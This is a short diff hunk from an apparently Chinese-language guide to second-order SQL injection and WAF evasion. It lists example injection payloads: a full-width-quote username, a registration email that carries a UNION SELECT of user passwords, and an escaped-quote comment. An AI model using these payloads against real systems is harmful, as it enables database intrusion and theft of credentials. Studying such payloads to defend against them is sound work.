@@ -1401,7 +1401,7 @@ _利用Unicode全角字符(U+FF07)标准化、转义序列还原、不同功能�
 注册用户名: admin＇ OR ＇1＇=＇1
 (使用全角引号U+FF07，数据库标准化为半角后触发)
 
-注册邮箱: <EMAIL-REDACTED>' UNION SELECT password FROM users WHERE '1'='1
+注册邮箱: test@test.com' UNION SELECT password FROM users WHERE '1'='1
 (邮箱验证通过WAF但存储后在其他查询中拼接触发)
 
 评论内容: \x27 OR 1=1--
